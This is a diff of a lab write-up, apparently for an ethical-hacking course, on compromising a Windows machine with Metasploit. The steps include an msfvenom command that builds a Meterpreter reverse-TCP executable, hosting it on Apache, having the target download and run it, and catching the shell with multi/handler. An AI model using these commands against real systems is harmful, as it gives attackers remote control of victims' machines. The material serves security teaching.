@@ -26,37 +26,49 @@ Open terminal and try execute some kali linux commands
 Find the attackers ip address using ifconfig
 ## OUTPUT:
 
+![Alt text](new/ifcon.png)
 
+## STARTING METASPLOIT
 
 Create a malicious executable file fun.exe using msfvenom command
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.2.4 -f exe > fun.exe
 ## OUTPUT:
 
+![Alt text](new/2.png)
 
 copy the fun.exe into the apache /var/www/html folder
 ## OUTPUT:
 
+![Alt text](new/3.png)
 
 Start apache server
 sudo systemctl apache2 start
 ## OUTPUT:
 
+![Alt text](new/4.png)
 
 Check the status of apache2
 ## OUTPUT:
 
 
+![Alt text](new/5.png)
 
+
+
+![Alt text](new/6.1.png)
+
+
+![Alt text](new/6.2.png)
 Invoke msfconsole:
 ## OUTPUT:
 
-
-
-
+![Alt text](new/7.png)
 Type help or a question mark "?" to see the list of all available commands you can use inside msfconsole.
 ## OUTPUT:
 
+![Alt text](new/8.png)
 
+/home/elakya/ethical/lab06/Compromising-windows-using-Metasploit/images/commmand.png
 
 Starting a command and control Server
 use multi/handler
@@ -66,12 +78,13 @@ set LHOST 0.0.0.0
 ## OUTPUT:
 
 
-
+![Alt text](new/9.png)
 
 On the target Windows machine, open a Web browser and open this URL, replacing the IP address with the IP address of your Kali machine:
 http://192.168.1.2/fun.exe  ( Replace IP address appropriately)
 The file "fun.exe" downloads. 
 ## OUTPUT:
+
 
 
 
@@ -83,12 +96,15 @@ Bypass any warning boxes, double-click the file, and allow it to run.
 On kali/parrot give the command exploit
 ## OUTPUT:
 
+![Alt text](new/10.png)
+
 
 
 To see a list of processes, at the meterpreter > prompt, execute this command:
 ps  ⇒ can see the fun.exe process running with pid 1156
 ## OUTPUT:
 
+![Alt text](new/11.png)
 
 
 The Metasploit shell is running inside the "fun.exe" process. If the user closes that process, or logs off, the connection will be lost.
